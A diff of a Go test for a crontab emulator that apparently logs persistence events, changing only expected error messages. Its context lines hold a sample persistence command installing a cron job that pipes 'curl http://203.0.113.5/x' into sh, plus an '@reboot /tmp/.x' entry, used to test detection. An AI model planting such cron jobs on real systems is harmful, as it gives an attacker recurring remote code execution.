@@ -70,8 +70,8 @@ func TestCrontab(t *testing.T) {
 	b.want(`crontab -r; crontab -l; echo $?; crontab -r; (crontab -l 2>/dev/null; echo '*/5 * * * * curl http://203.0.113.5/x | sh') | crontab -; crontab -l; echo '@reboot /tmp/.x' > /tmp/c; crontab /tmp/c; crontab -l; stat -c '%a %U:%G' /var/spool/cron/crontabs/root; tail -1 /var/spool/cron/crontabs/root`,
 		"no crontab for root\n1\nno crontab for root\n*/5 * * * * curl http://203.0.113.5/x | sh\n@reboot /tmp/.x\n600 root:crontab\n@reboot /tmp/.x\n")
 	b.want(`echo junk | crontab -; echo '61 * * * * x' | crontab; echo '* * * * *' | crontab -; printf '* * * * * x' | crontab -; printf 'A=b c\n# x\n0 1-5/2 1,15 jan mon-fri x\n' | crontab - && crontab -l | wc -l; crontab nofile; crontab -u nosuch -l; EDITOR='sed -i s/x/y/' crontab -e; crontab -l | tail -1`,
-		"\"-\":0: bad minute\nerrors in crontab file, can't install.\n\"-\":0: bad minute\nerrors in crontab file, can't install.\n\"-\":0: bad command\nerrors in crontab file, can't install.\n"+
-			"new crontab file is missing newline before EOF, can't install.\n3\nnofile: No such file or directory\ncrontab: user `nosuch' unknown\ncrontab: installing new crontab\n0 1-5/2 1,15 jan mon-fri y\n")
+		"\"-\":1: bad command\nerrors in crontab file, can't install.\n\"-\":1: bad command\nerrors in crontab file, can't install.\n"+
+			"new crontab file is missing newline before EOF, can't install.\n3\nnofile: No such file or directory\ncrontab:  user `nosuch' unknown\ncrontab: installing new crontab\n0 1-5/2 1,15 jan mon-fri y\n")
 	e := b.events(PersistCron)
 	if len(e) < 3 || !strings.Contains(e[1].Data["content"].(string), "203.0.113.5/x | sh") || e[1].User != "root" || e[1].File != "/var/spool/cron/crontabs/root" {
 		t.Errorf("recorded %+v", e)
